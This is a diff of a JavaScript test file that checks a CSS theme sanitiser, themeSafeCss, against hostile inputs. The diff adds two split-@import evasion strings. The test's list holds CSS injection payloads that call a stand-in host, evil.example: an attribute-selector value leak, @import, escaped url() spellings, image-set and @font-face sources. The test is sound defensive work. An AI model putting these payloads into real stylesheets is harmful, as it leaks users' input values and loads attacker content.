@@ -22,7 +22,8 @@ test('a hand-off is followed only onto a server this device already syncs with',
 test('a theme can\'t fetch anything, however the address is spelled', () => {
   const bad = ['input[value^="a"]{background:url(https://evil.example/a)}', '@import "https://evil.example/x.css";body{color:red}',
     'a{background:u\\72l(https://evil.example)}', 'a{background:URL  ("https://evil.example")}', 'a{background:image-set("https://evil.example/a" 1x)}',
-    '@font-face{font-family:x;src:url(https://evil.example/f)}', 'a{background:\\75\\72\\6c(https://evil.example)}'];
+    '@font-face{font-family:x;src:url(https://evil.example/f)}', 'a{background:\\75\\72\\6c(https://evil.example)}',
+    '@im@import x;port "https://evil.example/a.css";', '@@import x;import "https://evil.example/a.css";'];
   for (const css of bad) { const out = themeSafeCss(css); assert.ok(!/url\s*\(|image-set\s*\(|@import|\\/i.test(out), css + ' -> ' + out); }
   const plain = ':root{--bg:#101010;--accent:rgb(1,2,3)} .row{border-radius:8px}';
   assert.strictEqual(themeSafeCss(plain), plain);
